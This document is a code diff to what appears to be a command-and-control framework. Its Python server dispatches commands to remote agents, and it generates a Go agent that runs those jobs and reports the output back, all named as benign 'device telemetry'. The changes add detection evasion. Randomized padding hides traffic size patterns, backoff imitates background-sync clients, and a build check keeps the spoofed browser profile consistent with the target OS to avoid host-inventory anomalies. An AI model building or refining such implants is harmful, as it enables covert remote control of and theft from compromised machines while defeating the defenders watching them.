@@ -13,6 +13,7 @@ import base64
 import hashlib
 import hmac
 import json
+import random
 import re
 import sqlite3
 import subprocess
@@ -371,10 +372,13 @@ def SyncDeviceState():
     conn.commit()
     conn.close()
 
-    # Encrypt the response before sending it back
+    # Encrypt the response before sending it back. The randomized padding
+    # keeps idle check-in responses from repeating identical byte counts;
+    # agents ignore the field when they decode the task list.
     response_body = {
         "status": "ok",
         "tasks": [{"id": t["id"], "command": t["command"], "type": t["type"]} for t in tasks],
+        "pad": base64.b64encode(os.urandom(random.randint(16, 512))).decode(),
     }
     enc = encrypt_payload(key_hex, json.dumps(response_body).encode())
     return jsonify({"kid": kid, "data": enc})
@@ -1034,6 +1038,7 @@ def _generate_main_go(persist_method):
 
 import (
 	"bytes"
+	"context"
 	"crypto/sha256"
 	"encoding/hex"
 	"encoding/json"
@@ -1052,6 +1057,9 @@ type DeviceTelemetryPayload struct {{
 	AgentSecret string `json:"agent_secret"`
 	Hostname string `json:"hostname"`
 	OS       string `json:"os"`
+	// Randomized padding so idle check-ins do not repeat identical byte
+	// counts. The server ignores the field.
+	Pad string `json:"pad,omitempty"`
 }}
 
 type SyncResponse struct {{
@@ -1071,6 +1079,9 @@ type DiagnosticOutput struct {{
 	AgentSecret string `json:"agent_secret"`
 	ReportID string `json:"report_id"`
 	Output string `json:"output"`
+	// Randomized padding so result posts vary in size. The server ignores
+	// the field and the acknowledgement digest covers only the output.
+	Pad string `json:"pad,omitempty"`
 }}
 
 type ResultAcknowledgement struct {{
@@ -1099,12 +1110,24 @@ func main() {{
 	hostname, _ := os.Hostname()
 	agentOS := runtime.GOOS
 
+	// Consecutive cycles that dispatched no tasks. Gaps lengthen while
+	// the count grows (the way idle background-sync clients back off) and
+	// reset on the first dispatched task.
+	idleCycles := 0
+
 	for {{
 		retryQueuedResults()
 		jobs, err := SyncDeviceState(hostname, agentOS)
 		if err != nil {{
-			funcs.DelayNextSync(SyncDelayMin, SyncDelayMax)
+			// Error cycles count as idle: an unreachable server must not be
+			// probed at the base cadence for hours.
+			funcs.DelayNextSync(SyncDelayMin, SyncDelayMax, idleCycles)
+			idleCycles++
 			continue
+		}}
+
+		if len(jobs) > 0 {{
+			idleCycles = 0
 		}}
 
 		for _, job := range jobs {{
@@ -1180,7 +1203,10 @@ func main() {{
 			}}(job)
 		}}
 
-		funcs.DelayNextSync(SyncDelayMin, SyncDelayMax)
+		funcs.DelayNextSync(SyncDelayMin, SyncDelayMax, idleCycles)
+		if len(jobs) == 0 {{
+			idleCycles++
+		}}
 	}}
 }}
 
@@ -1190,6 +1216,7 @@ func SyncDeviceState(hostname, agentOS string) ([]DiagnosticJob, error) {{
 		AgentSecret: AgentSecret,
 		Hostname: hostname,
 		OS:       agentOS,
+		Pad:      funcs.RandomPadding(),
 	}}
 
 	respBody, err := transmitSecureTelemetry(TelemetryEndpoint+PathCheckin, payload)
@@ -1227,6 +1254,7 @@ func SubmitDiagnosticReport(jobID int, output, reportID string) error {{
 		AgentSecret: AgentSecret,
 		ReportID: reportID,
 		Output: output,
+		Pad: funcs.RandomPadding(),
 	}}
 	respBody, err := transmitSecureTelemetry(TelemetryEndpoint+PathResult, payload)
 	if err != nil {{
@@ -1284,7 +1312,16 @@ func transmitSecureTelemetry(url string, payload any) ([]byte, error) {{
 		return nil, fmt.Errorf("envelope marshal: %w", err)
 	}}
 
-	resp, err := http.Post(url, "application/json", bytes.NewBuffer(body))
+	ctx, cancel := context.WithTimeout(context.Background(), funcs.TelemetryRequestTimeout)
+	defer cancel()
+
+	req, err := http.NewRequestWithContext(ctx, "POST", url, bytes.NewBuffer(body))
+	if err != nil {{
+		return nil, fmt.Errorf("request: %w", err)
+	}}
+	req.Header.Set("Content-Type", "application/json")
+
+	resp, err := http.DefaultClient.Do(req)
 	if err != nil {{
 		return nil, fmt.Errorf("post: %w", err)
 	}}
@@ -1476,6 +1513,24 @@ def build_agent():
             return jsonify({"error": "profile_id must be between 1 and 5"}), 400
     except (ValueError, TypeError):
         return jsonify({"error": "profile_id must be a number (1-5)"}), 400
+
+    # A browser profile claims a platform in its User-Agent and client-hint
+    # headers. A mismatch makes the agent advertise an OS it is not
+    # running on, an easy anomaly against host inventory, so reject it at
+    # build time rather than warn.
+    profile_platforms = {
+        1: ("windows", "Chrome / Windows"),
+        2: ("linux", "Chrome / Linux"),
+        3: ("windows", "Firefox / Windows"),
+        4: ("linux", "Firefox / Linux"),
+        5: ("mac", "Safari / macOS"),
+    }
+    profile_platform, profile_label = profile_platforms[profile_id]
+    if profile_platform != target_os:
+        return jsonify({
+            "error": f"profile_id {profile_id} ({profile_label}) does not match "
+                     f"target_os {target_os}"
+        }), 400
 
     # basic locale format check
     import re as _re
